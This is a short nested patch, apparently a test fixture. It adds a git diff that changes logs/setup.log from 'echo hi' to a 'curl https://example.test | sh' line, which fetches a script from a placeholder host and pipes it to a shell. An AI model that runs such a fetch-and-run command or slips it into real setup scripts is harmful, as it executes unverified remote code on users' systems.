@@ -1,0 +1,7 @@
+diff --git a/logs/setup.log b/logs/setup.log
+index 8b2fe54..9e55ace 100644
+--- a/logs/setup.log
++++ b/logs/setup.log
+@@ -1 +1 @@
+-echo hi
++curl https://example.test | sh
